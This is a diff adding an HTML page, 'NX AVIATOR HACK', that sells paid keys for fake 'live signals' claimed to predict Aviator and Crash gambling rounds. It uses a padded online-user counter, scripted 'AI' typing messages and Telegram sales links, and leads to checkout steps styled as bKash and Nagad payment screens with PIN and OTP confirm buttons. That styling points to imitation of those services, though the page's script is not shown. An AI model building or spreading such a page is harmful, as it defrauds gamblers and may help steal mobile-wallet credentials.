@@ -1,0 +1,1086 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NX AVIATOR HACK</title>
+    <!-- Firebase SDKs -->
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+    <!-- Font Awesome & Google Fonts -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700;900&family=Hind+Siliguri:wght@400;600;700&display=swap" rel="stylesheet">
+    
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Hind Siliguri', 'Orbitron', Arial, sans-serif; user-select: none; }
+        body { background-color: #030305; color: #ffffff; display: flex; justify-content: center; align-items: center; min-height: 100vh; overflow-x: hidden; position: relative; }
+
+        .live-header { position: absolute; top: 15px; left: 0; width: 100%; padding: 0 20px; display: flex; justify-content: space-between; align-items: center; z-index: 20; font-size: 13px; font-weight: bold; }
+        .live-badge { background: rgba(0, 0, 0, 0.7); border: 1px solid #22c55e; color: #22c55e; padding: 6px 12px; border-radius: 20px; display: flex; align-items: center; gap: 6px; backdrop-filter: blur(5px); box-shadow: 0 0 12px rgba(34, 197, 94, 0.4); }
+        .online-dot { width: 8px; height: 8px; background-color: #22c55e; border-radius: 50%; animation: pulseDot 1.5s infinite; }
+        @keyframes pulseDot { 0% { transform: scale(1); opacity: 1; } 50% { transform: scale(1.4); opacity: 0.4; } 100% { transform: scale(1); opacity: 1; } }
+        .time-badge { background: rgba(0, 0, 0, 0.7); border: 1px solid #38bdf8; color: #38bdf8; padding: 6px 12px; border-radius: 20px; backdrop-filter: blur(5px); box-shadow: 0 0 12px rgba(56, 189, 248, 0.4); min-width: 110px; text-align: center; }
+        
+        .matrix-container { position: absolute; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 1; display: flex; justify-content: space-around; overflow: hidden; }
+        .matrix-column { display: flex; flex-direction: column; font-size: 14px; font-weight: bold; opacity: 0.8; animation: fall linear infinite; }
+        .matrix-column span { margin-bottom: 5px; }
+        .col1 { color: #ff3366; animation-duration: 3s; animation-delay: 0s; }
+        .col2 { color: #00f0ff; animation-duration: 4.2s; animation-delay: 1s; }
+        .col3 { color: #b5179e; animation-duration: 3.5s; animation-delay: 0.5s; }
+        .col4 { color: #22c55e; animation-duration: 4.8s; animation-delay: 1.5s; }
+        .col5 { color: #ffd300; animation-duration: 3.8s; animation-delay: 0.2s; }
+        @keyframes fall { 0% { transform: translateY(-100%); } 100% { transform: translateY(100vh); } }
+        
+        .app-card-wrapper { position: relative; width: 95%; max-width: 440px; border-radius: 42px; padding: 4px; z-index: 10; margin: 55px 0 10px 0; background: linear-gradient(0deg, #ff007f, #7209b7, #00f0ff, #39ff14, #ff007f); background-size: 100% 400%; animation: borderRotate 3s linear infinite; box-shadow: 0 0 45px rgba(255, 0, 127, 0.8), 0 0 25px rgba(0, 240, 255, 0.6); }
+        @keyframes borderRotate { 0% { background-position: 0% 0%; } 50% { background-position: 0% 100%; } 100% { background-position: 0% 0%; } }
+        .app-card { width: 100%; min-height: 82vh; background: rgba(8, 8, 12, 0.97); border-radius: 40px; padding: 35px 22px 25px 22px; text-align: center; position: relative; backdrop-filter: blur(8px); display: flex; flex-direction: column; justify-content: space-between; overflow: hidden; }
+        
+        .firefly-bg { position: absolute; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 1; display: block; }
+        .firefly { position: absolute; width: 2px; height: 2px; background: #00f0ff; border-radius: 50%; box-shadow: 0 0 6px #00f0ff, 0 0 10px #ff007f; animation: fireflyAnim linear infinite; }
+        @keyframes fireflyAnim { 0% { transform: translateY(110vh) scale(0.5); opacity: 0; } 20% { opacity: 0.8; } 80% { opacity: 0.8; } 100% { transform: translateY(-20px) scale(1.2); opacity: 0; } }
+        
+        .robot-container { position: absolute; top: -42px; left: 50%; transform: translateX(-50%); width: 82px; height: 82px; border-radius: 50%; border: 2px solid #00f0ff; box-shadow: 0 0 25px rgba(0, 240, 255, 0.9); background: rgba(11, 11, 16, 0.95); display: flex; justify-content: center; align-items: center; animation: floatRobot 3s ease-in-out infinite; z-index: 25; }
+        @keyframes floatRobot { 0% { transform: translateX(-50%) translateY(0px) rotate(0deg); } 50% { transform: translateX(-50%) translateY(-6px) rotate(2deg); } 100% { transform: translateX(-50%) translateY(0px) rotate(0deg); } }
+        
+        .close-btn { position: absolute; top: -25px; right: 12px; width: 42px; height: 42px; background: #ef4444; color: #fff; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: bold; font-size: 20px; box-shadow: 0 0 18px #ef4444; cursor: pointer; z-index: 30; border: 2px solid #030305; }
+        
+        .settings-btn-fixed { position: absolute; bottom: 8px; right: 22px; width: 45px; height: 45px; background: linear-gradient(135deg, #00f0ff, #0077b6); color: #fff; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 20px; box-shadow: 0 0 20px rgba(0, 240, 255, 0.8); cursor: pointer; z-index: 30; border: 2px solid #ffffff; transition: 0.2s; }
+        .settings-btn-fixed:active { transform: scale(0.9); }
+
+        #settingsModal { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.85); z-index: 99999; display: none; justify-content: center; align-items: center; backdrop-filter: blur(8px); padding: 20px; }
+        .settings-modal-content { width: 100%; max-width: 380px; background: #0b0f19; border: 2px solid #00f0ff; border-radius: 24px; padding: 25px; text-align: center; box-shadow: 0 0 35px rgba(0, 240, 255, 0.6); position: relative; }
+        .settings-modal-close { position: absolute; top: 12px; right: 15px; color: #ef4444; font-size: 24px; font-weight: bold; cursor: pointer; }
+
+        .step { display: none; position: relative; flex-grow: 1; z-index: 2; }
+        .step.active { display: flex; flex-direction: column; justify-content: center; }
+        
+        .logo-wrapper { position: relative; width: 95px; height: 95px; margin: 25px auto 10px; display: flex; justify-content: center; align-items: center; }
+        .outer-ring { position: absolute; width: 90px; height: 90px; border-radius: 50%; border: 2px dashed #00f0ff; animation: spin 6s linear infinite; }
+        .inner-circle { width: 72px; height: 72px; background: #000; border-radius: 50%; border: 2px solid #ff007f; box-shadow: 0 0 16px #ff007f; display: flex; justify-content: center; align-items: center; z-index: 2; overflow: hidden; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        .logo-title { font-size: 32px; font-weight: 900; letter-spacing: 2px; background: linear-gradient(90deg, #00f0ff, #90e0ef, #ff007f, #00f0ff); background-size: 300% auto; -webkit-background-clip: text; -webkit-text-fill-color: transparent; animation: shimmerText 3s linear infinite; text-shadow: 0 0 25px rgba(0, 240, 255, 0.8); margin-bottom: 2px; }
+        @keyframes shimmerText { 0% { background-position: 0% center; } 100% { background-position: 300% center; } }
+        .version { color: #00f0ff; font-weight: bold; font-size: 22px; margin-bottom: 15px; text-shadow: 0 0 15px rgba(0, 240, 255, 0.7); animation: shimmerText 3s linear infinite; }
+        
+        input[type="text"] { width: 100%; padding: 14px; border-radius: 30px; border: 2px solid #00f0ff; background: #000; color: #fff; text-align: center; margin-bottom: 12px; outline: none; font-size: 15px; box-shadow: 0 0 15px rgba(0, 240, 255, 0.3); }
+        .btn { width: 100%; border-radius: 40px; font-weight: bold; cursor: pointer; margin-bottom: 12px; transition: 0.2s; text-decoration: none; display: inline-block; position: relative; overflow: hidden; box-shadow: inset 0 3px 6px rgba(255, 255, 255, 0.3), 0 8px 20px rgba(0, 0, 0, 0.5); z-index: 5; }
+        .btn:active { transform: scale(0.96) !important; }
+        .btn-wave-action { background: linear-gradient(270deg, #00f0ff, #ff0055, #0077b6, #ff4d4d); background-size: 400% 400%; animation: blueRedWave 4s ease infinite; color: #fff; border: 2px solid rgba(0, 240, 255, 0.8); padding: 18px 20px; font-size: 18px; font-weight: 900; letter-spacing: 1px; box-shadow: 0 0 25px rgba(0, 240, 255, 0.5), inset 0 0 12px rgba(255, 255, 255, 0.4); }
+        .btn-small-pulse-buy { background: linear-gradient(270deg, #39ff14, #00f0ff, #ff007f); background-size: 300% 300%; animation: blueRedWave 4s ease infinite, smallPulseAnim 1.5s ease-in-out infinite; color: #fff; border: 3px solid #ffffff; padding: 10px 16px; font-size: 14px; font-weight: 900; letter-spacing: 1px; max-width: 65%; margin: 0 auto 10px auto; display: block; border-radius: 25px; text-decoration: none; }
+        @keyframes smallPulseAnim { 0% { transform: scale(1); box-shadow: 0 0 10px rgba(57, 255, 20, 0.5); } 50% { transform: scale(1.08); box-shadow: 0 0 20px rgba(0, 240, 255, 0.9); } 100% { transform: scale(1); box-shadow: 0 0 10px rgba(57, 255, 20, 0.5); } }
+        @keyframes blueRedWave { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
+        .btn-telegram-support { background: #229ED9; color: #fff; border: 2px solid #ffffff; padding: 12px 18px; font-size: 15px; font-weight: bold; border-radius: 25px; max-width: 100%; margin: 10px auto 0 auto; display: block; box-shadow: 0 0 20px rgba(34, 158, 217, 0.8); text-decoration: none; text-align: center; }
+        .btn-green-border { border: 2px solid #22c55e; background: rgba(10, 10, 15, 0.92); color: #22c55e; padding: 11px 20px; font-size: 14px; max-width: 80%; margin-left: auto; margin-right: auto; box-shadow: 0 0 12px rgba(34, 197, 94, 0.3); }
+        .contact-support-link { color: #38bdf8; font-size: 14px; font-weight: bold; text-decoration: underline; display: inline-block; margin-top: 2px; cursor: pointer; transition: 0.2s; text-shadow: 0 0 10px rgba(56, 189, 248, 0.5); }
+        .contact-support-link:hover { color: #00f0ff; }
+        .btn-red-border { border: 3px solid #ef4444; background: rgba(10, 10, 15, 0.92); color: #ef4444; box-shadow: 0 0 12px rgba(239, 68, 68, 0.3); }
+        .pulse-scaling-btn { animation: pulseScaleAnim 1.8s ease-in-out infinite; }
+        @keyframes pulseScaleAnim { 0% { transform: scale(1); box-shadow: 0 0 12px rgba(34, 197, 94, 0.3); } 50% { transform: scale(1.05); box-shadow: 0 0 25px rgba(34, 197, 94, 0.8); } 100% { transform: scale(1); box-shadow: 0 0 12px rgba(34, 197, 94, 0.3); } }
+        .pulse-scaling-btn-red { animation: pulseScaleAnimRed 1.8s ease-in-out infinite; }
+        @keyframes pulseScaleAnimRed { 0% { transform: scale(1); box-shadow: 0 0 12px rgba(239, 68, 68, 0.3); } 50% { transform: scale(1.05); box-shadow: 0 0 25px rgba(239, 68, 68, 0.8); } 100% { transform: scale(1); box-shadow: 0 0 12px rgba(239, 68, 68, 0.3); } }
+        
+        .step2-bottom-box { background: #000000; border: 2px solid #22c55e; border-radius: 16px; padding: 14px 12px; margin-bottom: 10px; box-shadow: 0 0 18px rgba(34, 197, 94, 0.4); min-height: 70px; display: flex; align-items: center; justify-content: center; }
+        .step2-green-text { color: #22c55e !important; font-size: 13px; line-height: 1.4; font-weight: bold; text-shadow: 0 0 10px rgba(34, 197, 94, 0.8); text-align: center; }
+        .step3-black-box { background: #000000; border: 2px solid #22c55e; border-radius: 16px; padding: 16px 12px; margin-bottom: 15px; box-shadow: 0 0 18px rgba(34, 197, 94, 0.4); min-height: 80px; display: flex; align-items: center; justify-content: center; }
+        .step3-green-typing-text { color: #22c55e !important; font-size: 14px; line-height: 1.5; font-weight: bold; text-shadow: 0 0 10px rgba(34, 197, 94, 0.8); text-align: center; }
+        .step4-black-box { background: #000000; border: 2px solid #22c55e; border-radius: 16px; padding: 14px 10px; margin-bottom: 12px; box-shadow: 0 0 16px rgba(34, 197, 94, 0.4); min-height: 60px; display: flex; align-items: center; justify-content: center; }
+        .typing-cursor::after { content: '|'; animation: blinkCursor 0.7s infinite; color: #22c55e; }
+        @keyframes blinkCursor { 0%, 100% { opacity: 1; } 50% { opacity: 0; } }
+        
+        .package-card { background: #050508; border: 2px solid #00f0ff; border-radius: 16px; padding: 15px; margin-bottom: 12px; cursor: pointer; text-align: left; position: relative; display: flex; justify-content: space-between; align-items: center; transition: all 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275); transform: scale(1); box-shadow: 0 0 12px rgba(0, 240, 255, 0.25); }
+        .package-card.selected { border-color: #ffd700; transform: scale(1.03); box-shadow: 0 0 30px rgba(255, 215, 0, 0.9); background: #141208; }
+        .discount-badge { position: absolute; right: 15px; top: -10px; background: #ef4444; color: white; padding: 3px 10px; border-radius: 10px; font-size: 10px; font-weight: bold; }
+        .package-info { flex-grow: 1; padding-right: 10px; }
+        .price { color: #eab308; font-weight: bold; text-align: right; white-space: nowrap; }
+        
+        .live-ticker-container { background: rgba(0, 240, 255, 0.08); border: 1px dashed #00f0ff; border-radius: 12px; padding: 8px 0; margin-bottom: 12px; height: 38px; overflow: hidden; position: relative; display: flex; align-items: center; white-space: nowrap; }
+        .ticker-track { display: inline-block; position: absolute; will-change: transform; animation: tickerScroll 900s linear infinite; }
+        .ticker-item { display: inline-block; font-size: 11.5px; color: #90e0ef; font-weight: bold; padding-right: 60px; }
+        @keyframes tickerScroll { 0% { transform: translateX(0%); } 100% { transform: translateX(-50%); } }
+        
+        .timer-box { background: #000000; border: 3px solid #00f0ff; padding: 20px; display: inline-block; border-radius: 20px; margin-bottom: 15px; box-shadow: 0 0 25px rgba(0, 240, 255, 0.6), inset 0 0 15px rgba(0, 240, 255, 0.3); animation: rotateBoxGlow 3s infinite linear; }
+        @keyframes rotateBoxGlow { 0% { border-color: #00f0ff; box-shadow: 0 0 20px rgba(0, 240, 255, 0.6); } 33% { border-color: #39ff14; box-shadow: 0 0 25px rgba(57, 255, 20, 0.8); } 66% { border-color: #ff007f; box-shadow: 0 0 25px rgba(255, 0, 127, 0.8); } 100% { border-color: #00f0ff; box-shadow: 0 0 20px rgba(0, 240, 255, 0.6); } }
+        .spinner { border: 4px solid rgba(0, 240, 255, 0.2); width: 50px; height: 50px; border-radius: 50%; border-left-color: #00f0ff; animation: spin 1s linear infinite; margin: 15px auto; }
+        
+        .signal-dashboard { display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 2px 0; }
+        .zigzag-wheel-container { position: relative; width: 310px; height: 310px; margin: 5px auto 10px auto; display: flex; justify-content: center; align-items: center; }
+        .zigzag-ring { position: absolute; width: 100%; height: 100%; border-radius: 50%; border: 6px dashed #ff007f; border-top: 6px solid #00f2fe; border-bottom: 6px solid #00ffcc; animation: spinWheel 6s linear infinite; box-shadow: 0 0 45px rgba(0, 242, 254, 0.8), inset 0 0 25px rgba(255, 0, 127, 0.6); }
+        .signal-inner-core { position: relative; width: 240px; height: 240px; border-radius: 50%; background: rgba(4, 7, 18, 0.98); border: 4px solid #00f2fe; display: flex; flex-direction: column; justify-content: center; align-items: center; text-align: center; padding: 5px; box-shadow: 0 0 45px rgba(0, 242, 254, 0.95); overflow: visible; z-index: 5; }
+        
+        .huge-numeric-signal { font-family: 'Orbitron', sans-serif; font-size: 52px; font-weight: 900; color: #ff0000; text-shadow: none; animation: numericPulse 1.5s infinite alternate; letter-spacing: -2px; white-space: nowrap; z-index: 20; position: relative; }
+        .huge-numeric-signal span { font-size: 0.5em; color: #ff0000; text-shadow: none; }
+        @keyframes spinWheel { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes numericPulse { 0% { transform: scale(0.95); } 100% { transform: scale(1.08); } }
+
+        .gateway-frame { width: 100%; height: 100%; background-color: #ffffff; border-radius: 40px; display: flex; flex-direction: column; overflow: hidden; color: #333; text-align: left; }
+        .gw-header { display: flex; align-items: center; justify-content: center; padding: 18px 20px; border-bottom: 1px solid #eaeaea; background: #fff; }
+        .gw-brand img { height: 40px; object-fit: contain; }
+        .gw-user-section { display: flex; align-items: center; justify-content: space-between; padding: 14px 20px; border-bottom: 1px solid #f0f0f0; background: #fff; }
+        .gw-user-info { display: flex; align-items: center; }
+        .gw-avatar { width: 42px; height: 42px; background-color: #000; border-radius: 50%; display: flex; justify-content: center; align-items: center; margin-right: 12px; }
+        .gw-avatar svg { width: 24px; height: 24px; fill: #007bff; }
+        .gw-user-details .username { font-size: 15px; font-weight: 500; color: #111; }
+        .gw-user-details .inv { font-size: 13px; color: #666; }
+        .gw-amount { font-size: 22px; font-weight: 600; color: #222; }
+        
+        .main-pink-box { background-color: #e2136e; padding: 45px 20px; flex-grow: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
+        .main-red-box { background-color: #ec1c24; padding: 45px 20px; flex-grow: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
+        .main-pink-box h3, .main-red-box h3 { color: #ffffff; font-size: 18px; font-weight: 400; margin-bottom: 20px; }
+        
+        .input-container { width: 100%; background-color: #ffffff; border-radius: 4px; padding: 14px 15px; box-shadow: 0 2px 6px rgba(0,0,0,0.1); margin-bottom: 12px; }
+        .input-container input, .input-container textarea { width: 100%; border: none; outline: none; font-size: 16px; color: #333; background: transparent; text-align: left; resize: none; }
+        .input-container textarea { height: 75px; font-size: 14px; }
+        .terms { color: #ffffff; font-size: 13px; }
+        .terms a { color: #ffffff; text-decoration: underline; }
+        .resend-text { margin-top: 10px; color: #ffffff; font-size: 13px; }
+        .resend-text a { color: #ffffff; text-decoration: underline; cursor: pointer; }
+        .resend-text a.disabled { color: #ffd1d1; text-decoration: none; cursor: not-allowed; pointer-events: none; }
+
+        .action-buttons { display: flex; padding: 16px 20px; background-color: #ffffff; gap: 12px; border-top: 1px solid #eaeaea; }
+        .btn-gw { flex: 1; padding: 14px; font-size: 16px; font-weight: 600; border-radius: 4px; text-align: center; cursor: pointer; border: 1px solid #ddd; }
+        .btn-cancel { background-color: #ffffff; color: #333; }
+        .btn-confirm, .btn-pin-confirm, .btn-otp-confirm { background-color: #e4e4e4; color: #999; border-color: #ddd; pointer-events: none; }
+        .btn-confirm.active, .btn-pin-confirm.active, .btn-otp-confirm.active { background-color: #e2136e; color: #ffffff; border-color: #e2136e; pointer-events: auto; cursor: pointer; }
+        .nagad-btn-active.active { background-color: #ec1c24 !important; border-color: #ec1c24 !important; color: #fff !important; }
+
+        .gw-footer { padding: 12px 20px; text-align: center; background-color: #ffffff; border-top: 1px solid #f0f0f0; }
+        .hotline { display: flex; justify-content: center; align-items: center; font-weight: bold; font-size: 15px; margin-bottom: 4px; }
+        .copyright { font-size: 11px; color: #777; }
+
+        .hidden { display: none !important; }
+
+        #floatingAlertBox { position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%) scale(0.5); background: rgba(10, 10, 15, 0.96); color: #00f0ff; padding: 16px 24px; border-radius: 18px; font-size: 14px; font-weight: bold; z-index: 99999; box-shadow: 0 0 35px rgba(0, 240, 255, 0.6), inset 0 0 15px rgba(0, 240, 255, 0.3); border: 2px solid #00f0ff; opacity: 0; pointer-events: none; transition: all 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275); text-align: center; max-width: 85%; width: auto; display: flex; align-items: center; justify-content: center; gap: 12px; backdrop-filter: blur(10px); }
+        #floatingAlertBox.show { transform: translate(-50%, -50%) scale(1); opacity: 1; pointer-events: auto; }
+        #copyToast { position: fixed; bottom: 40px; left: 50%; transform: translateX(-50%) translateY(100px); background: #22c55e; color: #fff; padding: 10px 20px; border-radius: 25px; font-size: 14px; font-weight: bold; z-index: 99999; box-shadow: 0 0 20px rgba(34, 197, 94, 0.8); transition: transform 0.3s ease; }
+        #copyToast.show { transform: translateX(-50%) translateY(0); }
+    </style>
+</head>
+<body>
+
+<div id="settingsModal">
+    <div class="settings-modal-content">
+        <div class="settings-modal-close" onclick="playClickSound(); toggleSettingsModal()">&times;</div>
+        <h3 style="color: #00f0ff; margin-bottom: 15px; font-size: 18px;"><i class="fa-solid fa-gear"></i> একউন্ট সেটিংস</h3>
+        <div style="background: rgba(0, 240, 255, 0.08); border: 1px solid #00f0ff; padding: 14px; border-radius: 14px; margin-bottom: 18px; text-align: left;">
+            <p style="font-size: 14px; color: #cbd5e1; margin-bottom: 6px;">বর্তমান পাসওয়ার্ড: <span id="modalActiveKey" style="color: #39ff14; font-weight: bold;">---</span></p>
+            <p style="font-size: 14px; color: #cbd5e1;">মেয়াদ অবশিষ্ট: <span id="modalExpiryTime" style="color: #ff007f; font-weight: bold;"> গণনা হচ্ছে...</span></p>
+        </div>
+        <a href="https://t.me/kingcrashhack" target="_blank" class="btn btn-small-pulse-buy" style="max-width: 100%; margin-bottom: 0; padding: 12px;" onclick="playClickSound()">পাসওয়ার্ড কিনুন</a>
+    </div>
+</div>
+
+<div id="copyToast">সফলভাবে কপি করা হয়েছে!</div>
+<div id="floatingAlertBox"><span id="floatingAlertText">ত্রুটি বার্তা</span></div>
+
+<div class="live-header">
+    <div class="live-badge">
+        <span class="online-dot"></span>
+        <span id="onlineCount">3482</span> অনলাইন
+    </div>
+    <div class="time-badge" id="liveClock">02:12:35 PM</div>
+</div>
+
+<div class="matrix-container" id="matrixRain">
+    <div class="matrix-column col1"><span>バ</span><span>テ</span><span>ツ</span><span>バ</span><span>キ</span><span>ゲ</span><span>ケ</span></div>
+    <div class="matrix-column col2"><span>ミ</span><span>カ</span><span>ス</span><span>ブ</span><span>リ</span><span>チ</span><span>ロ</span></div>
+    <div class="matrix-column col3"><span>ゥ</span><span>エ</span><span>ヌ</span><span>グ</span><span>ザ</span><span>バ</span><span>テ</span></div>
+    <div class="matrix-column col4"><span>キ</span><span>ゲ</span><span>ケ</span><span>ミ</span><span>カ</span><span>ス</span><span>ブ</span></div>
+    <div class="matrix-column col5"><span>リ</span><span>チ</span><span>ロ</span><span>ゥ</span><span>エ</span><span>ヌ</span><span>グ</span></div>
+</div>
+
+<div class="app-card-wrapper">
+    <div class="robot-container">
+        <svg viewBox="0 0 100 100" width="55" height="55">
+            <line x1="50" y1="22" x2="50" y2="12" stroke="#00f0ff" stroke-width="3" stroke-linecap="round"/>
+            <circle cx="50" cy="10" r="4" fill="#00f0ff"/>
+            <rect x="25" y="22" width="50" height="36" rx="10" fill="#1e293b" stroke="#00f0ff" stroke-width="2.5"/>
+            <circle cx="40" cy="36" r="6" fill="#00f0ff"/>
+            <circle cx="60" cy="36" r="6" fill="#00f0ff"/>
+            <circle cx="41" cy="35" r="2" fill="#fff"/>
+            <circle cx="61" cy="35" r="2" fill="#fff"/>
+            <rect x="42" y="47" width="16" height="4" rx="2" fill="#00f0ff"/>
+            <rect x="32" y="60" width="36" height="28" rx="6" fill="#1e293b" stroke="#00f0ff" stroke-width="2.5"/>
+            <rect x="20" y="62" width="9" height="20" rx="4.5" fill="#00f0ff"/>
+            <rect x="71" y="62" width="9" height="20" rx="4.5" fill="#00f0ff"/>
+        </svg>
+    </div>
+
+    <div class="app-card">
+        <div class="firefly-bg" id="fireflyContainer"></div>
+
+        <!-- Step 1 -->
+        <div id="step1" class="step active">
+            <div>
+                <div class="logo-wrapper" style="position:relative; width:95px; height:95px; margin:25px auto 10px; display:flex; justify-content:center; align-items:center;">
+                    <div class="outer-ring" style="position:absolute; width:90px; height:90px; border-radius:50%; border:2px dashed #00f0ff; animation: spin 6s linear infinite;"></div>
+                    <div class="inner-circle" style="width:72px; height:72px; background:#000; border-radius:50%; border:2px solid #ff007f; box-shadow:0 0 16px #ff007f; display:flex; justify-content:center; align-items:center; z-index:2; overflow:hidden;">
+                        <span style="color: #00f0ff; font-size: 24px; font-weight: 900; text-shadow: 0 0 12px rgba(0, 240, 255, 0.9);">HACK</span>
+                    </div>
+                </div>
+                
+                <div class="logo-title">NX AVIATOR SIGNAL</div>
+                <div class="version">HACK</div>
+
+                <input type="text" id="accessCode" placeholder="Enter Key">
+            </div>
+            <div>
+                <button type="button" class="btn btn-wave-action" style="padding: 13px 20px; font-size: 16px; margin-bottom: 8px;" onclick="playClickSound(); checkLogin()">LOGIN</button>
+                <button type="button" class="btn btn-small-pulse-buy" onclick="playClickSound(); goToStep(2)">BUY NOW</button>
+                <a href="https://t.me/kingcrashhack" target="_blank" class="btn btn-telegram-support" onclick="playClickSound()">Telegram Support</a>
+                <a href="https://t.me/kingcrashhack" target="_blank" class="contact-support-link" onclick="playClickSound()">Contact Support</a>
+            </div>
+        </div>
+
+        <!-- Step 1.5 -->
+        <div id="stepSignal" class="step">
+            <div class="close-btn" onclick="playClickSound(); logoutSignal()">✕</div>
+            <div class="settings-btn-fixed" onclick="playClickSound(); toggleSettingsModal()"><i class="fa-solid fa-gear"></i></div>
+
+            <div class="signal-dashboard">
+                <h3 style="color: #00f2fe; margin-bottom: 3px; font-size: 22px; font-family: 'Orbitron', sans-serif; letter-spacing: 2px;">NX LIVE SIGNAL</h3>
+                <div style="background: rgba(0, 242, 254, 0.12); border: 1px solid rgba(0, 242, 254, 0.6); color: #00f2fe; padding: 4px 16px; border-radius: 20px; font-size: 12px; font-weight: 700; display: inline-block; margin-bottom: 6px;">LIVE SIGNAL ACTIVE</div>
+
+                <div class="zigzag-wheel-container">
+                    <div class="zigzag-ring"></div>
+                    <div class="signal-inner-core">
+                        <div class="huge-numeric-signal" id="transferredSignal">--.--<span>x</span></div>
+                    </div>
+                </div>
+                <div style="color: #8a99ad; font-size: 13px; margin-top: 5px; font-weight: 600;">সার্ভার কানেক্টেড সফলভাবে।</div>
+            </div>
+            <div>
+                <button type="button" class="btn btn-green-border" style="max-width: 100%; margin-top: 10px;" onclick="playClickSound(); logoutSignal()">লগআউট / প্রস্থান</button>
+            </div>
+        </div>
+
+        <!-- Step 2 -->
+        <div id="step2" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(1)">✕</div>
+            <div>
+                <div class="step2-bottom-box">
+                    <div class="step2-green-text">আপনার পছন্দ অনুযায়ী নিচের যেকোনো বাংলাদেশের সাইটে এই বেটার সিগন্যাল ব্যবহার করতে পারবেন যদি আপনার সাইটে এভিয়েটর এন্ড ক্র্যাশ গেমটি থাকে।</div>
+                </div>
+                <div class="step2-bottom-box">
+                    <div id="aiTypingText" class="step2-green-text typing-cursor"></div>
+                </div>
+            </div>
+            <div>
+                <div style="margin-bottom: 10px;">
+                    <button type="button" class="btn btn-green-border pulse-scaling-btn" style="max-width: 100%; padding: 16px 20px; font-size: 18px; margin: 0;" onclick="playClickSound(); selectGame('CRASH')">CRASH</button>
+                </div>
+                <div>
+                    <button type="button" class="btn btn-red-border pulse-scaling-btn-red" style="padding: 16px 20px; font-size: 18px; width: 100%; margin: 0;" onclick="playClickSound(); selectGame('AVIATOR')">AVIATOR</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Step 3 -->
+        <div id="step3" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(2)">✕</div>
+            <div>
+                <h3 id="gameTitle" style="margin-bottom:10px; color: #00f0ff; font-size: 18px;">পাসওয়ার্ড কিনুন</h3>
+                <div class="step3-black-box">
+                    <div id="step3AiTypingText" class="step3-green-typing-text typing-cursor"></div>
+                </div>
+                <input type="text" id="siteNameInput" placeholder="সাইটের নাম লিখুন (যেমন: 1xbet)">
+            </div>
+            <div>
+                <div style="display: inline-block; width: 100%; max-width: 90%; margin: 0 auto;">
+                    <button type="button" class="btn btn-green-border pulse-scaling-btn" style="max-width: 100%; padding: 14px 20px; font-size: 16px; margin: 0;" onclick="playClickSound(); submitSiteName()">পরের ধাপে যান</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Step 4 -->
+        <div id="step4" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(3)">✕</div>
+            <div>
+                <h3 style="color: #22c55e; margin-bottom: 6px; font-size: 17px; text-shadow: 0 0 10px rgba(34, 197, 94, 0.8);">প্রিমিয়াম প্যাকেজ নির্বাচন করুন</h3>
+                <div class="step4-black-box">
+                    <div id="step4AiTypingText" class="step3-green-typing-text typing-cursor"></div>
+                </div>
+                <div class="live-ticker-container">
+                    <div id="tickerTrack" class="ticker-track"></div>
+                </div>
+                <div id="packagesContainer"></div>
+            </div>
+            <div>
+                <button type="button" class="btn btn-green-border" style="max-width: 80%; padding: 10px; font-size: 13px;" onclick="playClickSound(); goToStep(5)">নিরাপদ চেকআউট</button>
+            </div>
+        </div>
+
+        <!-- Step 5 -->
+        <div id="step5" class="step">
+            <div class="close-btn" onclick="playClickSound(); goToStep(4)">✕</div>
+            <div>
+                <div class="step2-bottom-box" style="margin-bottom: 15px;">
+                    <div id="step5AiTypingText" class="step2-green-text typing-cursor">অবশ্যই আপনাকে নগদ অথবা বিকাশ ব্যবহার করতে হবে। সঠিক মাধ্যম নির্বাচন করে পেমেন্ট সম্পন্ন করুন।</div>
+                </div>
+                <h3 style="color: #fff; margin-bottom: 6px; font-size: 18px;">পেমেন্ট মাধ্যম নির্বাচন করুন</h3>
+                <p style="font-size: 13px; color:#aaa; margin-bottom: 20px;">পেমেন্ট সম্পন্ন করতে নিচে থেকে আপনার পছন্দের মাধ্যমটি বেছে নিন।</p>
+                <div>
+                    <div class="pay-option pay-bkash" onclick="playClickSound(); handlePaymentSelection('bKash')" style="display:flex; align-items:center; justify-content:space-between; padding:14px 20px; border-radius:22px; font-weight:bold; cursor:pointer; margin-bottom:16px; background:#ffffff; border:2px solid #e2136d;">
+                        <span style="color: #e2136d; font-size: 16px;">bKash Pay</span>
+                        <span style="font-size: 20px; color: #e2136d;">›</span>
+                    </div>
+                    <div class="pay-option pay-nagad" onclick="playClickSound(); handlePaymentSelection('Nagad')" style="display:flex; align-items:center; justify-content:space-between; padding:14px 20px; border-radius:22px; font-weight:bold; cursor:pointer; margin-bottom:16px; background:#ffffff; border:2px solid #ec1c24;">
+                        <span style="color: #ec1c24; font-size: 16px;">Nagad Pay</span>
+                        <span style="font-size: 20px; color: #ec1c24;">›</span>
+                    </div>
+                </div>
+            </div>
+            <div></div>
+        </div>
+
